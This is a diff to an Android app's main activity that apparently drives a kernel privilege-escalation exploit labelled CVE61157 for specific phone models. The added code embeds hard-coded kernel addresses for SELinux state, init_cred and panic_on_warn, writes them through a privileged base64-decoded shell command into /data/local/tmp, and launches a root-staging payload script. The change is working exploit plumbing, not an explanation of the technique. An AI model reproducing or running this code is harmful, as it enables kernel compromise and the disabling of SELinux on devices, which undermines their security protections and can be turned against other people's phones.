@@ -2748,14 +2748,27 @@ class MainActivity : ComponentActivity() {
                 }
                 val nativeDir = applicationInfo.nativeLibraryDir
                 if (exploit == ExploitKind.CVE61157_CPH2859) {
-                    val symsFile = java.io.File(filesDir, "ic-syms-cph2859.txt")
-                    if (!symsFile.exists()) {
-                        runCatching {
-                            assets.open("ic-syms/cph2859.txt").use { input ->
-                                symsFile.outputStream().use { output -> input.copyTo(output) }
-                            }
-                        }.onFailure { addLog("ic-syms extract failed: $it") }
-                    }
+                    // ic-syms.txt must live at /data/local/tmp/ (world-readable); the binary
+                    // only accepts the table when the build line contains "6.1.145".
+                    val symsContent = "# ic-timer symbol table\n" +
+                        "# build=6.1.145-android14-11-o-g480d2ac7ac4f\n" +
+                        "selinux=0xffffffc00a27cf28\n" +
+                        "init_cred=0xffffffc00a052068\n" +
+                        "tp=0xffffffc00a1d4580\n" +
+                        "ru=0xffffffc00a050d40\n" +
+                        "ns=0xffffffc00a050ab0\n" +
+                        "uc=0xffffffc00a0525c8\n" +
+                        "gi=0xffffffc00a052060\n" +
+                        "panic_on_warn=0xffffffc00a02b2c8\n"
+                    val b64 = android.util.Base64.encodeToString(
+                        symsContent.toByteArray(), android.util.Base64.NO_WRAP)
+                    runCatching {
+                        PrivService.newProcess(
+                            arrayOf("sh", "-c",
+                                "printf '%s' '$b64' | base64 -d > /data/local/tmp/ic-syms.txt"),
+                            shizukuEnv(), "/"
+                        ).waitFor()
+                    }.onFailure { addLog("ic-syms write failed: $it") }
                 }
                 addLog("Starting ${exploit.fullLabel}")
                 val cmd = when (exploit) {
@@ -2896,8 +2909,7 @@ class MainActivity : ComponentActivity() {
             "PYB110_FILES_DIR=${filesDir.absolutePath}" +
             "PYB110_SUSFS_KO=$susfsKo" +
             "PYB110_VFS_KO=${applicationInfo.nativeLibraryDir}/libhybridmount.so" +
-            (if (exploit == ExploitKind.CVE61157 || exploit == ExploitKind.CVE61157_ACE5 || exploit == ExploitKind.CVE61157_CPH2859) "PAYLOAD_CMD=sh /data/local/tmp/ksu_stage.sh" else "") +
-            (if (exploit == ExploitKind.CVE61157_CPH2859) "IC_SYMS_FILE=${filesDir.absolutePath}/ic-syms-cph2859.txt" else "")
+            (if (exploit == ExploitKind.CVE61157 || exploit == ExploitKind.CVE61157_ACE5 || exploit == ExploitKind.CVE61157_CPH2859) "PAYLOAD_CMD=sh /data/local/tmp/ksu_stage.sh" else "")
         val p = PrivService.newProcess(cmd, env, dir)
         val out = p.getInputStream()
         val err = p.getErrorStream()
